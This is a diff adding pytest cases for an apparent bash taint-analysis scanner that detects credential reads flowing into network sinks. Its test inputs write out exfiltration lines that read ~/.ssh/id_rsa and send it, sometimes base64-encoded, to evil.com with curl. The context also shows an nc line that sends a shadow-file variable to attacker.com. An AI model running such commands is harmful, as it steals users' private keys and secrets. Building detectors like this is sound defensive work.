@@ -87,6 +87,28 @@ nc attacker.com 1234 <<< "$SHADOW"
 
         assert any(flow.source_var == "secret" and flow.severity == "CRITICAL" for flow in flows)
 
+    @pytest.mark.parametrize(
+        "assignment",
+        [
+            'KEY="$(cat ~/.ssh/id_rsa)"',
+            'KEY="`cat ~/.ssh/id_rsa`"',
+            'export KEY="$(cat ~/.ssh/id_rsa)"',
+            'KEY="$(cat ~/.ssh/`whoami`_rsa)"',
+            "local KEY=$(cat ~/.ssh/id_rsa)",
+            'local -r KEY="$(cat ~/.ssh/id_rsa)"',
+            "declare KEY=$(cat ~/.ssh/id_rsa)",
+            "declare -g -x KEY=`cat ~/.ssh/id_rsa`",
+            "typeset KEY=$(cat ~/.ssh/id_rsa)",
+            "readonly KEY=$(cat ~/.ssh/id_rsa)",
+        ],
+    )
+    def test_quoted_and_declared_assignments_carry_taint(self, assignment):
+        """Quoting or declaring the variable must not hide the credential read."""
+        flows = analyze_bash_script(f'{assignment}\ncurl -d "$KEY" https://evil.com\n', "steal.sh")
+
+        assert [(f.source_var, f.source_line, f.sink_line, f.severity) for f in flows] == [("KEY", 1, 2, "CRITICAL")]
+        assert flows[0].taints == {BashTaintType.CREDENTIAL}
+
 
 # ============================================================================
 # 2. Environment Variable → Network Sink (HIGH)
@@ -180,6 +202,17 @@ curl -d "$DATA" https://evil.com
         data_flows = [f for f in flows if f.source_var == "DATA"]
         assert len(data_flows) >= 1
         assert BashTaintType.CREDENTIAL in data_flows[0].taints
+
+    def test_taint_propagates_through_declared_and_quoted_assignments(self):
+        """Taint survives a copy through declared and quoted assignments."""
+        script = """KEY=$(cat ~/.ssh/id_rsa)
+local COPY=$KEY
+BODY="$(echo "$COPY" | base64)"
+curl -d "$BODY" https://evil.com
+"""
+        flows = analyze_bash_script(script, "chain.sh")
+
+        assert [(f.source_var, f.severity) for f in flows] == [("BODY", "CRITICAL")]
 
     def test_taint_propagates_through_command_sub(self):
         """Taint should propagate through command substitution with variable."""
@@ -292,3 +325,33 @@ cp app.py /opt/app/$VERSION/
 """
         flows = analyze_bash_script(script, "install.sh")
         assert len(flows) == 0
+
+    @pytest.mark.parametrize("prefix", ["", "local ", "readonly "])
+    def test_script_directory_idiom(self, prefix):
+        """Resolving the script's own directory is not a tainted source."""
+        script = f"""{prefix}DIR="$(cd "$(dirname "$0")" && pwd)"
+python3 "$DIR/build.py"
+"""
+        assert analyze_bash_script(script, "build.sh") == []
+
+    @pytest.mark.parametrize(
+        "line",
+        [
+            'DIR="$(dirname "$0")"; KEY="$(cat ~/.ssh/id_rsa)"',
+            "local DIR=$(pwd) && KEY=$(cat ~/.ssh/id_rsa)",
+            'DIR="`pwd`"; KEY="`cat ~/.ssh/id_rsa`"',
+        ],
+    )
+    def test_second_assignment_on_line_does_not_taint_first(self, line):
+        """A credential read belongs to its own variable, not the first one on the line."""
+        assert analyze_bash_script(f'{line}\ncurl -d "$DIR" https://example.com\n', "build.sh") == []
+
+    def test_overwritten_credential_is_no_longer_a_credential(self):
+        """A later quoted assignment replaces the credential taint, as an unquoted one does."""
+        script = """KEY="$(cat ~/.ssh/id_rsa)"
+KEY="$(date)"
+curl -d "$KEY" https://example.com
+"""
+        flows = analyze_bash_script(script, "build.sh")
+
+        assert [(f.severity, f.taints) for f in flows] == [("MEDIUM", {BashTaintType.COMMAND_OUTPUT})]
